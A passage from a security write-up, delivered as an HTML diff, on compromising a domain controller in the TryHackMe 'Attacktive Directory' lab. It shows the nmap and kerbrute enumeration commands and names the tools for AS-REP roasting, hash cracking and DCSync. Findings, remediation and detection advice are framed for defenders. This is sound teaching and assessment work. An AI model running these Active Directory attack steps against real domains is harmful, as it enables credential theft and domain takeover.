@@ -1,0 +1,597 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Attacktive Directory: AS-REP roasting to DCSync | Write-up | Ahmed Mahmoud (svfear)</title>
+<meta name="description" content="Attack chain write-up for the TryHackMe Attacktive Directory lab: AS-REP roasting, credentials on a readable share, DCSync replication rights and Pass-the-Hash, with findings, detection and ATT&amp;CK mapping.">
+<link rel="canonical" href="https://svfear.github.io/attacktive-directory-writeup.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="Attacktive Directory: AS-REP roasting to DCSync">
+<meta property="og:description" content="Attack chain write-up for the TryHackMe Attacktive Directory lab: AS-REP roasting, credentials on a readable share, DCSync replication rights and Pass-the-Hash, with findings, detection and ATT&amp;CK mapping.">
+<meta property="og:url" content="https://svfear.github.io/attacktive-directory-writeup.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Attacktive Directory: AS-REP roasting to DCSync">
+<meta name="twitter:description" content="Attack chain write-up for the TryHackMe Attacktive Directory lab: AS-REP roasting, credentials on a readable share, DCSync replication rights and Pass-the-Hash, with findings, detection and ATT&amp;CK mapping.">
+  <meta name="theme-color" content="#0a0a0a"/>
+  <meta property="article:author" content="Ahmed Mahmoud"/>
+  <style>
+    :root {
+      --bg:#0a0a0a;
+      --panel:#111111;
+      --accent:#e74c3c;
+      --muted:#a1a1a1;
+      --text:#e8e8e8;
+      --code-bg:#0e0e0e;
+      --card-radius:12px;
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+    }
+    html, body {height:100%;}
+    body {
+      margin:0;
+      background:linear-gradient(180deg,var(--bg),#0e0e0e 80%);
+      color:var(--text);
+      padding:36px;
+      line-height:1.5;
+      -webkit-font-smoothing:antialiased;
+      -moz-osx-font-smoothing:grayscale;
+    }
+    .container {max-width:980px;margin:0 auto;}
+    header {
+      display:flex;
+      gap:18px;
+      align-items:center;
+      margin-bottom:22px;
+    }
+    .logo {
+      width:72px;height:72px;
+      border-radius:12px;
+      background:linear-gradient(135deg,var(--accent),#7b241c);
+      display:flex;align-items:center;justify-content:center;
+      font-weight:800;font-size:22px;color:var(--bg);
+      box-shadow:0 6px 18px rgba(15,30,20,0.6);
+    }
+    h1 {margin:0;font-size:28px;}
+    .meta {color:var(--muted);margin-top:6px;font-size:14px;}
+    .card {
+      background:linear-gradient(180deg, rgba(255,255,255,0.02), rgba(0,0,0,0.04));
+      border-radius:var(--card-radius);
+      padding:18px;margin-bottom:18px;
+      box-shadow:0 8px 30px rgba(4,10,6,0.45);
+      border:1px solid rgba(43,108,87,0.07);
+    }
+    nav.toc {display:flex;gap:12px;flex-wrap:wrap;margin-bottom:14px;}
+    nav.toc a {
+      color:var(--muted);text-decoration:none;
+      background:rgba(255,255,255,0.02);
+      padding:8px 10px;border-radius:10px;
+      border:1px solid rgba(255,255,255,0.02);
+      font-size:13px;
+    }
+    section h2 {font-size:18px;color:var(--accent);margin-top:6px;}
+    pre {
+      background:var(--code-bg);padding:12px;border-radius:10px;
+      overflow:auto;font-family:"Source Code Pro",ui-monospace,SFMono-Regular,Menlo,Monaco,"Roboto Mono",monospace;
+      font-size:13px;border:1px solid rgba(0,0,0,0.2);
+    }
+    code {color:var(--text);}
+    .img-wrap {margin:12px 0;border-radius:8px;overflow:hidden;border:1px solid rgba(255,255,255,0.03);background:#0b0b0b;padding:8px;}
+    img.screenshot {max-width:100%;height:auto;display:block;border-radius:6px;}
+    footer {margin-top:26px;color:var(--muted);font-size:13px;}
+    .tag {display:inline-block;background:rgba(231,76,60,0.12);color:var(--muted);padding:6px 8px;border-radius:8px;margin-right:8px;font-size:12px;}
+  
+.hero{position:relative;overflow:hidden;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;background:radial-gradient(120% 140% at 85% 0%,rgba(231,76,60,.22),transparent 55%),linear-gradient(180deg,#121212,#0b0b0b);padding:clamp(18px,4vw,34px);margin:0 0 22px}
+.hero:before{content:"";position:absolute;inset:0;background-image:linear-gradient(rgba(255,255,255,.035) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.035) 1px,transparent 1px);background-size:28px 28px;-webkit-mask-image:linear-gradient(90deg,transparent,#000 70%);mask-image:linear-gradient(90deg,transparent,#000 70%);pointer-events:none}
+.hero-in{position:relative;display:flex;gap:clamp(14px,3vw,28px);align-items:center}
+.hero-ico{flex:0 0 auto;width:clamp(64px,14vw,120px);height:clamp(64px,14vw,120px);border:1px solid #7b241c;background:#0d0d0d;display:grid;place-items:center;box-shadow:0 0 28px rgba(231,76,60,.25)}
+.hero-ico{border-radius:50%;overflow:hidden;border:2px solid #7b241c}.hero .hero-ico img{width:100%!important;height:100%!important;object-fit:cover;display:block;margin:0!important;border-radius:50%;box-shadow:none!important;border:0!important}
+.hero-k{font:12px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.2em;text-transform:uppercase;color:#e74c3c;margin:0 0 8px}
+.hero h1{font:700 clamp(2rem,7.5vw,3.6rem)/1 'Rajdhani',system-ui,sans-serif;letter-spacing:.02em;margin:0;color:#f0f0f0;text-transform:uppercase}
+.hero h1 span{color:#e74c3c}
+.hero-sub{color:#bbb;font-size:clamp(13px,3.2vw,15px);margin:8px 0 0}
+.hero-stats{position:relative;display:grid;grid-template-columns:repeat(auto-fit,minmax(112px,1fr));gap:8px;margin-top:20px}
+.stat{border:1px solid #2a2a2a;background:rgba(10,10,10,.7);padding:9px 11px}
+.stat b{display:block;white-space:nowrap;font:700 clamp(1rem,3.6vw,1.2rem)/1.1 'Rajdhani',system-ui,sans-serif;color:#f0f0f0}
+.stat i{display:block;font:normal 10.5px/1.3 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.14em;text-transform:uppercase;color:#8f8f8f;margin-top:3px}
+.stat.hot b{color:#e74c3c}
+.take{margin:0;padding:0;list-style:none;display:grid;gap:8px}
+.take li{padding-left:18px;position:relative;color:#d6d6d6;font-size:14.5px;line-height:1.55}
+.take li:before{content:"";position:absolute;left:0;top:.62em;width:7px;height:7px;background:#e74c3c}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-top:12px}
+.chips span{font:11px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.1em;text-transform:uppercase;border:1px solid #3a3a3a;color:#bbb;padding:6px 8px}
+.ach{display:flex;gap:clamp(14px,3vw,24px);align-items:center;flex-wrap:wrap}
+.ach-card{flex:1 1 100%;display:block;max-width:560px}.ach-card img{width:100%;height:auto;margin:0;border:1px solid #2a2a2a;border-radius:6px;box-shadow:none;display:block}
+.ach-badge{flex:0 0 auto;width:132px;height:132px;position:relative;display:grid;place-items:center;text-align:center;background:radial-gradient(circle at 50% 35%,rgba(231,76,60,.28),#0d0d0d 70%);border:1px solid #7b241c;clip-path:polygon(50% 0,100% 25%,100% 75%,50% 100%,0 75%,0 25%)}
+.ach-badge b{display:block;font:700 1.9rem/1 'Rajdhani',system-ui,sans-serif;color:#f0f0f0}
+.ach-badge i{display:block;font:normal 10px/1.3 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.14em;text-transform:uppercase;color:#e74c3c;margin-top:4px}
+.ach-txt{flex:1 1 240px;min-width:0}
+.ach-txt h2{margin-top:0}
+.btnrow{display:flex;flex-wrap:wrap;gap:8px;margin-top:12px}
+.btnrow a{display:inline-block;border:1px solid #7b241c;color:#f0f0f0;text-decoration:none;padding:9px 12px;font:12px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.1em;text-transform:uppercase;background:rgba(231,76,60,.12)}
+.btnrow a:hover{border-color:#e74c3c}
+p code,li code{overflow-wrap:anywhere;word-break:break-word}
+pre{max-width:100%}
+.container,.card{min-width:0}
+@media(max-width:520px){.hero-in{flex-direction:column;align-items:flex-start}.ach-card{flex:1 1 100%;display:block;max-width:560px}.ach-card img{width:100%;height:auto;margin:0;border:1px solid #2a2a2a;border-radius:6px;box-shadow:none;display:block}
+.ach-badge{width:112px;height:112px}}
+.sv-graph{margin:18px 0 6px;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;background:#0d0d0d;padding:18px;font-family:'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace}
+.sv-graph-head{display:flex;justify-content:space-between;align-items:baseline;color:#e74c3c;font-size:13px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:14px}
+.sv-graph-head .sv-brand{color:#5a5a5a;font-size:11px;letter-spacing:.2em}
+.sv-ascii{margin:0 0 14px;padding:14px 16px;background:#111;border:1px solid #222;border-radius:8px;font:12.5px/1.7 'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace;color:#f0f0f0;overflow-x:auto;white-space:pre}
+.sv-ascii .e{color:#e74c3c}
+.sv-ascii .dim{color:#5a5a5a}
+.sv-legend{color:#5a5a5a;font-size:11px;letter-spacing:.06em;margin-bottom:14px}
+.sv-d{display:grid;grid-template-columns:34px 1fr;gap:12px;padding:7px 0;border-top:1px solid #1c1c1c}
+.sv-dn{color:#e74c3c;font-size:12px;padding-top:1px}
+.sv-dt{color:#a8a8a8;font-size:12.5px;line-height:1.55}
+.sv-dt code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:11.5px}
+.sv-stack{display:none}
+@media(max-width:560px){
+.sv-ascii{display:none}
+.sv-stack{display:block}
+}
+.sv-node{border:1px solid #2a2a2a;border-radius:8px;background:#111;padding:8px 12px;font-size:12.5px;color:#f0f0f0}
+.sv-node .dim{display:block;color:#5a5a5a;font-size:11px;margin-top:2px}
+.sv-edge{color:#e74c3c;font-size:11.5px;padding:5px 0 5px 16px}
+.sv-edge::before{content:"↓";margin-right:8px;color:#e74c3c}
+.draft-content pre.term{position:relative}
+.draft-content pre.term code .p{color:#e74c3c;font-weight:700}
+.draft-content pre.term code .c{color:#5a5a5a}
+.draft-content h3{color:#e74c3c;font:13px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;margin:22px 0 8px}
+.sv-table{background:#0d0d0d;width:100%;border-collapse:collapse;margin:10px 0;font-size:13px}
+.sv-table th{color:#e74c3c;font:11px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;text-align:left;padding:6px 10px;border-bottom:2px solid #e74c3c}
+.sv-table td{color:#c9c9c9;padding:7px 10px;border-bottom:1px solid #222;vertical-align:top}
+.sv-table td code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:12px}
+    pre{scrollbar-width:thin;scrollbar-color:#7b241c #0d0d0d}
+    pre::-webkit-scrollbar{height:8px;width:8px}
+    pre::-webkit-scrollbar-track{background:#0d0d0d}
+    pre::-webkit-scrollbar-thumb{background:#7b241c;border-radius:4px}
+    pre::-webkit-scrollbar-thumb:hover{background:#e74c3c}
+    pre::-webkit-scrollbar-corner{background:#0d0d0d}
+  </style>
+  
+  <style>
+.paste{border:2px dashed #f59e0b;background:rgba(245,158,11,.08);border-radius:10px;padding:16px 18px;margin:6px 0}
+.paste b{display:block;font:700 13px/1.2 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;color:#f59e0b;margin-bottom:6px}
+.paste span{color:#d6d6d6;font-size:14px}
+.paste-link{display:inline-block;border:2px dashed #f59e0b;color:#f59e0b;padding:9px 12px;font:12px/1 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.1em;text-transform:uppercase;background:rgba(245,158,11,.08)}
+.ach-ph{flex:1 1 100%;max-width:560px;border:2px dashed #f59e0b;border-radius:6px;background:rgba(245,158,11,.06);min-height:180px;display:grid;place-items:center;text-align:center;padding:18px;color:#f59e0b;font:12px/1.6 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.08em;text-transform:uppercase}
+.notes-note{color:#8f8f8f;font-size:13px;margin:0 0 10px}
+.hero-ico .term{font:700 clamp(1.4rem,4vw,2.2rem)/1 'Share Tech Mono',ui-monospace,monospace;color:#e74c3c}
+p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
+.diagram{background:var(--code-bg);border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;padding:16px 18px;font:13px/1.6 'Share Tech Mono',ui-monospace,monospace;color:#d6d6d6;overflow:auto;max-width:100%}
+.diagram .dl{color:#e74c3c}
+</style>
+<!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
+  <link rel="icon" href="favicon.ico?v=f2922aa923" sizes="any">
+  <link rel="icon" href="favicon.svg?v=da06f2a4a7" type="image/svg+xml">
+  <link rel="icon" href="favicon-32.png?v=1b86b669a7" sizes="32x32" type="image/png">
+  <link rel="icon" type="image/png" sizes="48x48" href="favicon-48.png?v=2abd3add33">
+  <link rel="icon" type="image/png" sizes="96x96" href="favicon-96.png?v=4ca69421d7">
+  <link rel="icon" type="image/png" sizes="192x192" href="favicon-192.png?v=3024ea28a2">
+  <link rel="apple-touch-icon" href="apple-touch-icon.png?v=2002c4ffe2">
+  <link rel="manifest" href="manifest.json?v=cdd6202bcc">
+<link rel="stylesheet" href="fonts.css?v=61d304cc16">
+<link rel="stylesheet" href="article.css?v=00cdc56597">
+<link rel="stylesheet" href="v2.css?v=1a51d7537c">
+<link rel="stylesheet" href="nav.css?v=35bec05980">
+<meta property="og:image" content="https://svfear.github.io/og-attacktive.png?v=8bc413d1d6">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="Attacktive Directory card: SVFEAR wordmark, the write-up title, and the target, platform, root causes and result of the chain.">
+<meta name="twitter:image" content="https://svfear.github.io/og-attacktive.png?v=8bc413d1d6">
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://svfear.github.io/"},{"@type":"ListItem","position":2,"name":"Write-ups","item":"https://svfear.github.io/writeups.html"},{"@type":"ListItem","position":3,"name":"Attacktive Directory: AS-REP roasting to DCSync","item":"https://svfear.github.io/attacktive-directory-writeup.html"}]}</script>
+</head>
+<body>
+<!-- mobile nav: markup in the HTML, state by CSS, JS only for Escape and scroll lock -->
+<input type="checkbox" id="mnav-t" class="mnav-t" aria-label="Open menu">
+<div class="mbar" role="banner">
+  <a class="mbar-mark" href="index.html">SVFEAR</a>
+  <label class="mbar-btn" for="mnav-t" aria-label="Menu"><span></span><span></span><span></span></label>
+</div>
+<nav class="mnav" id="mnav" aria-label="Site menu">
+  <div class="mnav-in">
+    <p class="mnav-h">Navigate</p>
+    <a class="mnav-l" href="index.html">Home</a>
+    <a class="mnav-l" href="writeups.html">Write-ups</a>
+    <a class="mnav-l" href="reports.html">Reports</a>
+    <a class="mnav-l" href="administrator-htb-writeup.html">Administrator</a>
+    <a class="mnav-l" href="intent-attack-surface-writeup.html">Intent</a>
+    <a class="mnav-l" href="smarthire-htb-writeup.html">SmartHire</a>
+    <a class="mnav-l" href="variatype-htb-writeup.html">Variatype</a>
+    <a class="mnav-l" href="cat-htb-writeup.html">Cat</a>
+    <a class="mnav-l" href="web-pen-methedology.html">Methodology</a>
+    <a class="mnav-l" href="index.html#capabilities">Capabilities</a>
+    <a class="mnav-l" href="index.html#experience">Experience</a>
+    <a class="mnav-l" href="index.html#credentials">Credentials</a>
+    <a class="mnav-l" href="resume.pdf?v=8718a8b474">CV</a>
+    <p class="mnav-h">Elsewhere</p>
+    <a class="mnav-l mnav-x" href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" target="_blank" rel="noopener noreferrer">HTB profile</a>
+    <a class="mnav-l mnav-x" href="https://github.com/svfear" target="_blank" rel="noopener noreferrer">GitHub</a>
+    <a class="mnav-l mnav-x" href="https://www.linkedin.com/in/ahmed-mahmoud-svfear4036742bb/" target="_blank" rel="noopener noreferrer">LinkedIn</a>
+    <a class="mnav-l mnav-x" href="https://associate.traztech.ca/verify/TT-ASSOC-2026-0051" target="_blank" rel="noopener noreferrer">TrazTech credential</a>
+  </div>
+</nav>
+<!-- end mobile nav -->
+<script src="nav-menu.js?v=51972b0747" defer></script>
+<header class="bar">
+  <div class="bar-in">
+    <a class="brand" href="index.html" aria-label="Ahmed Mahmoud, home">
+      <svg viewBox="0 0 32 32" aria-hidden="true" focusable="false"><path d="M29 5H11L4 13h19l-6 7H3" fill="none" stroke="currentColor" stroke-width="3.4" stroke-linejoin="miter"/><path d="M13 27h16l-5-5" fill="none" stroke="currentColor" stroke-width="3" stroke-linejoin="miter" opacity=".65"/></svg>
+      <b>SVFEAR</b>
+    </a>
+    <nav class="bar-nav" aria-label="Primary">
+      <a href="index.html#work">Work</a>
+      <a href="writeups.html" aria-current="page">Write-ups</a>
+      <a href="reports.html">Reports</a>
+      <a href="index.html#experience">Experience</a>
+      <a href="index.html#capabilities">Capabilities</a>
+      <a href="index.html#contact">Contact</a>
+    </nav>
+    <button class="kbtn" type="button" data-cmdk aria-label="Open command palette"><span>Search</span><kbd>&#8984;K</kbd></button>
+    <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf?v=8718a8b474">CV</a>
+  </div>
+</header>
+<div class="pbar"></div>
+<main class="wrap">
+  <div class="art-top">
+    <p class="crumb"><a href="writeups.html">Write-ups</a><span>/</span>TryHackMe</p>
+    <h1 class="art-title">Attacktive Directory: AS-REP roasting to DCSync</h1>
+    <p class="art-stand">A Windows Server 2019 domain controller in a TryHackMe lab, taken from no credentials in five steps. Four configuration decisions, no software exploit, and the log entries that would have caught each one.</p>
+<dl class="art-meta">
+<div><dt>Platform</dt><dd>TryHackMe</dd></div>
+<div><dt>Target</dt><dd>Windows Server 2019<small>Domain controller</small></dd></div>
+<div><dt>Completed</dt><dd>31 Dec 2026</dd></div>
+<div><dt>Scope</dt><dd>Isolated lab range<small>No client system</small></dd></div>
+<div><dt>Flags</dt><dd>0 published</dd></div>
+<div><dt>Evidence</dt><dd>Findings, detection<small>Attack path graph</small></dd></div>
+</dl>
+  </div>
+  <div class="art-layout">
+    <aside class="toc" id="toc" aria-label="Contents"></aside>
+    <article class="art-body">
+<section class="card" aria-label="Key takeaways">
+  <h2>Key takeaways</h2>
+  <ul class="take">
+    <li>Four misconfigurations, no exploit. Pre-authentication disabled on a service account, a dictionary password, credentials sitting on a readable share, and replication rights on a user account. Every step of this chain is a decision someone made about a setting, not a vulnerability in software.</li>
+    <li>Each finding handed over the credential the next one needed. On their own they are four findings in a report. In sequence they are domain compromise, and that is the argument for fixing them together rather than triaging them separately.</li>
+    <li>Detection existed at every step. A TGT request without pre-authentication, an object access carrying the replication rights, a network logon over NTLM and a service installed from ADMIN$. None of it needs a sensor; it needs audit policy that most estates leave off.</li>
+    <li>SYSTEM on a domain controller is the end of the assessment. Nothing above it exists inside the domain, so the work stops and the recommendation becomes containment rather than further pivoting.</li>
+  </ul>
+  <div class="chips"><span>Active Directory</span><span>Kerberos</span><span>AS-REP roasting</span><span>DCSync</span><span>Pass-the-Hash</span><span>Detection</span></div>
+</section>
+<section class="cs" aria-label="Case study record">
+  <p class="cs-k"><span>Case study record</span><span class="cs-meta">TryHackMe · Active Directory · authorised lab</span></p>
+  <dl class="cs-list">
+    <div><dt>Overview</dt><dd>A deliberately vulnerable Windows Server 2019 domain controller, compromised from no credentials to a SYSTEM shell by chaining four Active Directory misconfigurations. No memory corruption, no unpatched software and no CVE appears anywhere in the path.</dd></div>
+    <div><dt>Environment and scope</dt><dd>The TryHackMe room Attacktive Directory, an isolated lab range. The address in this write-up, 10.82.165.158, was assigned to the room instance for the session. One session on 31 December 2026.</dd></div>
+    <div><dt>Objective</dt><dd>Reach domain compromise from an unauthenticated position, and record which configuration allowed each step.</dd></div>
+    <div><dt>Method</dt><dd>Kerberos account enumeration, AS-REP roasting with offline cracking, SMB share enumeration, DCSync over the DRSUAPI interface, then Pass-the-Hash to a service on the domain controller.</dd></div>
+    <div><dt>Evidence</dt><dd>The attack path drawn below, four findings written as evidence, condition, criteria, risk and recommendation, and the Windows events each stage leaves behind. Recovered passwords, hashes and flags are masked.</dd></div>
+    <div><dt>Findings</dt><dd>Four root causes: replication rights on a non-DC account (Critical), credentials on a share readable by a service account (High), Kerberos pre-authentication disabled (High), and a guessable service account password (Medium).</dd></div>
+    <div><dt>Impact</dt><dd>Every credential in the domain, krbtgt included, and administrative control of the domain controller.</dd></div>
+    <div><dt>Remediation</dt><dd>Remove replication rights from non-DC principals, take credentials out of the share and restrict its access, enable pre-authentication, and replace service account passwords with managed secrets. Then rotate krbtgt twice, because the dump already happened.</dd></div>
+    <div><dt>Lessons</dt><dd>Each step was cheap and each one was logged. The gap was not detection capability, it was audit policy, alerting and a baseline of which accounts legitimately hold replication rights.</dd></div>
+  </dl>
+</section>
+    <section id="s1" class="card">
+      <h2>1. Scope and authorization</h2>
+      <div class="draft-content">
+      <p>The target was the TryHackMe room Attacktive Directory: one Windows Server 2019 domain controller built to be attacked, sitting in an isolated lab range. The address used here, <code>10.82.165.158</code>, was assigned to the room instance for the session and belonged to nothing else.</p>
+<ul>
+  <li><strong>Platform and permission.</strong> TryHackMe, room Attacktive Directory. The room exists to be attacked, and its own terms are the authorisation. No client, employer or third party was involved, so no other permission existed or was needed.</li>
+  <li><strong>Window.</strong> One session on 31 December 2026, from the first scan to a SYSTEM shell on the domain controller.</li>
+  <li><strong>Objective.</strong> Domain compromise starting from no credentials, and an accurate record of which configuration allowed each step.</li>
+  <li><strong>Deliberately not done.</strong> No persistence, no golden ticket, no group policy changes, and nothing read beyond the room's own flag files. The domain was left as found apart from the accounts and services the chain itself required.</li>
+  <li><strong>What is published.</strong> The chain, the commands and the reasoning. Recovered passwords, NTLM hashes and flags are masked. This is a lab write-up. It is not client work and it is not presented as client work.</li>
+</ul>
+      <p>That last distinction is worth a sentence of its own. A lab report and a client report are read differently, and blurring them costs a reader's trust in both. What transfers from this page to client work is the method: the order the chain was tested in, how each finding is judged against a requirement rather than an opinion, and what a defender would have seen.</p>
+      </div>
+    </section>
+    <section id="s2" class="card">
+      <h2>2. Environment and reconnaissance</h2>
+      <div class="draft-content">
+      <h3>The target</h3>
+<pre class="term"><code>
+<span class="p">$</span> nmap -sV -sC 10.82.165.158 -oG nmap
+</code></pre>
+<div class="tbl-wrap"><table class="sv-table">
+<thead><tr>
+<th>Port</th>
+<th>Service</th>
+<th>What it is</th>
+</tr></thead>
+<tbody>
+<tr><td>53</td><td>DNS</td><td>Simple DNS Plus</td></tr>
+<tr><td>80</td><td>HTTP</td><td>Microsoft IIS 10.0, default page</td></tr>
+<tr><td>88</td><td>Kerberos</td><td>the KDC for <code>spookysec.local</code></td></tr>
+<tr><td>135, 139</td><td>MSRPC, NetBIOS</td><td>Windows RPC and name service</td></tr>
+<tr><td>389, 3268</td><td>LDAP</td><td>the directory and the global catalog</td></tr>
+<tr><td>445</td><td>SMB</td><td>signing enabled and required</td></tr>
+<tr><td>3389</td><td>RDP</td><td>Terminal Services</td></tr>
+<tr><td>5985</td><td>WinRM</td><td>HTTPAPI 2.0</td></tr>
+</tbody></table></div>
+      <p>The scan identifies the role before any credential is used: Kerberos on 88, LDAP and the global catalog on 389 and 3268, SMB, RDP and WinRM. The build number <code>10.0.17763</code> is Windows Server 2019, which the SYSTEM shell later confirms.</p>
+      <p>One control on this host is worth naming because it removes a shortcut. SMB signing is enabled and required, which is the default on a domain controller. With signing enforced, NTLM relay to SMB is not available, so the chain could not be handed a session by a third party's authentication. It had to earn a credential at each step, through Kerberos and a share. That is a setting the estate got right, and it is why this write-up has no relay in it.</p>
+      <h3>Hostname disclosure</h3>
+<pre class="term"><code>
+<span class="p">$</span> nmap -p 3389 --script rdp-ntlm-info 10.82.165.158
+</code></pre>
+      <p>The script sends an incomplete CredSSP authentication request with null credentials, and the service answers with an NTLMSSP message carrying the machine's names and its OS build. On this host it returned the DNS computer name <code>ATTACKTIVEDIREC.spookysec.local</code> and product version <code>10.0.17763</code>. That is a hostname disclosure to an unauthenticated client, and it is also how the domain name on this page was confirmed.</p>
+      <p>An earlier draft of this write-up attributed the hostname to an SSL certificate on RDP. That was wrong. RDP does not serve a certificate to <code>ssl-cert</code>, and the disclosure comes from the NTLM negotiation the <code>rdp-ntlm-info</code> script performs. The correction is recorded here on purpose: a reader who knows the difference would rightly distrust every other claim on a page that got that one wrong.</p>
+      <h3>Account enumeration</h3>
+<pre class="term"><code>
+<span class="p">$</span> kerbrute userenum --dc 10.82.165.158 -d spookysec.local \
+    /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt \
+    --output kerbrute_users.txt
+</code></pre>
+<pre class="term"><code>
+<span class="p">$</span> grep "VALID USERNAME" kerbrute_users.txt | awk '{print $NF}' \
+    | cut -d'@' -f1 | sort -u
+</code></pre>
+      <p>The run returned seven names: <code>administrator</code>, <code>backup</code>, <code>darkstar</code>, <code>james</code>, <code>paradox</code>, <code>robin</code> and <code>svc-admin</code>. Kerbrute sends an AS-REQ for each candidate name and reads the KDC's answer. A name that does not exist returns <code>KDC_ERR_C_PRINCIPAL_UNKNOWN</code>; a name that exists returns <code>KDC_ERR_PREAUTH_REQUIRED</code>. No password is submitted, so no bad-password counter moves and lockout policy is never engaged. The cost of the technique is noise, not risk.</p>
+      <p>Two of the seven accounts name their own purpose. <code>svc-admin</code> is a service account, the class most likely to hold an exception to a policy, and <code>backup</code> is the account whose job is to hold copies of things. The list is also a finding in itself: an unauthenticated client learned the naming convention of the domain. RID cycling over anonymous SMB would have produced the same list by a second route, which is the check I should have run at the time (see section 9).</p>
+      </div>
+    </section>
+    <section id="s3" class="card">
+      <h2>3. Findings</h2>
+      <div class="draft-content">
+      <p>Four root causes, each written as evidence, condition, criteria, risk and recommendation. They are ranked by the order I would fix them, not by the order they appear in the chain. The first one removes the ability to take the domain even if the other three stay exactly as they are.</p>
+<div class="tbl-wrap"><table class="sv-table">
+<thead><tr>
+<th>Ref</th>
+<th>Root cause</th>
+<th>Severity</th>
+<th>What it gives an attacker</th>
+</tr></thead>
+<tbody>
+<tr><td>F1</td><td>Replication rights held by a non-DC account</td><td>Critical</td><td>Every hash in the domain, krbtgt included</td></tr>
+<tr><td>F2</td><td>Credentials stored on a share a service account can read</td><td>High</td><td>A second account with more privilege than the first</td></tr>
+<tr><td>F3</td><td>Kerberos pre-authentication disabled on a service account</td><td>High</td><td>A crackable hash with no credentials at all</td></tr>
+<tr><td>F4</td><td>Guessable service account password</td><td>Medium</td><td>Turns the hash from F3 into a working login</td></tr>
+</tbody></table></div>
+      <h3>F1. Replication rights held by a non-DC account (Critical)</h3>
+      <p><strong>Evidence.</strong> Authenticating as <code>backup</code>, <code>secretsdump.py -just-dc-ntlm</code> returned the domain's credential material, the Administrator NT hash and <code>krbtgt</code> among it (section 8).</p>
+      <p><strong>Condition.</strong> The <code>backup</code> account holds <code>DS-Replication-Get-Changes</code> and <code>DS-Replication-Get-Changes-All</code> on the domain object. Those rights exist so that a domain controller can pull changes from a peer. On a user account they let the holder ask a domain controller for credential material directly, over the DRSUAPI interface, without a shell on the host and without touching the directory database.</p>
+      <p><strong>Criteria.</strong> CWE-269, improper privilege management. Microsoft grants replication rights by default to Domain Controllers, Domain Admins, Enterprise Admins and Administrators. Any other holder is an anomaly that needs a documented operational reason, and a backup product that needs the rights should hold them on a service account with a managed password and no interactive logon, not on an account named <code>backup</code>.</p>
+      <p><strong>Risk.</strong> Every credential in the domain in a single request, from an ordinary authenticated session that looks like replication traffic. The dump includes <code>krbtgt</code>, so the impact survives a password reset of every user in the directory. This is the finding that ends the assessment.</p>
+      <p><strong>Recommendation.</strong> Enumerate every principal with the two replication rights on the domain naming context and remove them from anything that is not a domain controller or a documented, monitored sync account. Then treat the domain as compromised rather than the account as compromised: rotate <code>krbtgt</code> twice with a gap longer than the maximum ticket lifetime, then every privileged credential, then every account the dump covered. Removing the rights stops the next attack. It does nothing about the one that already happened.</p>
+      <h3>F2. Credentials stored on a share a service account can read (High)</h3>
+      <p><strong>Evidence.</strong> As <code>svc-admin</code>, <code>smbclient -L</code> showed the <code>backup</code> share with read access. The file <code>backup_credentials.txt</code> inside it held a base64 string that decoded to a second account's username and password.</p>
+      <p><strong>Condition.</strong> A share named for backups is readable by a service account, and it holds a credential file. The base64 encoding gave no protection: it is reversible with one command and needs no key. Whoever wrote the file treated encoding as a control.</p>
+      <p><strong>Criteria.</strong> CWE-732, incorrect permission assignment for a critical resource, and CWE-312, cleartext storage of sensitive information.</p>
+      <p><strong>Risk.</strong> A low-value service account becomes a higher-value one, which is exactly what happened here: <code>svc-admin</code> could not replicate, and <code>backup</code> could. The file also implies a process: something writes those credentials on a schedule, so deleting the file without changing the process guarantees it comes back.</p>
+      <p><strong>Recommendation.</strong> Delete the file and find what wrote it. Restrict the share ACL to the accounts that actually run backups. Move the secret into a managed store, a group managed service account or a secret manager, so that no file needs to exist. Then search the rest of the estate for the same pattern, starting with share names containing backup, scripts, IT and old, and with any file whose contents decode cleanly.</p>
+      <h3>F3. Kerberos pre-authentication disabled on a service account (High)</h3>
+      <p><strong>Evidence.</strong> <code>GetNPUsers.py</code> returned an AS-REP for <code>svc-admin</code> with no credentials supplied. <code>hashcat -m 18200</code> recovered the account password offline.</p>
+      <p><strong>Condition.</strong> <code>svc-admin</code> has <code>DONT_REQ_PREAUTH</code> set in <code>userAccountControl</code>. The AS-REP is encrypted with a key derived from the account password, and pre-authentication exists precisely to stop that material being handed to anyone who asks.</p>
+      <p><strong>Criteria.</strong> CWE-522, insufficiently protected credentials. The setting is off by default in Active Directory, so every instance of it is a deliberate change made by someone, usually to make an old application work.</p>
